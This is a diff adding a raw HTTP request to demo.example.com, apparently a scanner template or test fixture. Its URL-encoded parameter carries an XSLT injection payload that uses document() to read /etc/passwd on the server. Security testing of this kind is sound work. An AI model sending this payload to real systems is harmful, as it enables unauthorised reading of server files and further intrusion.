@@ -1,0 +1,4 @@
+GET /a?input=%3Cxsl%3Aapply-templates%2Bselect%3D%22document%28%27file%3A%2F%2F%2Fetc%2Fpasswd%27%29%22%2F%3E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
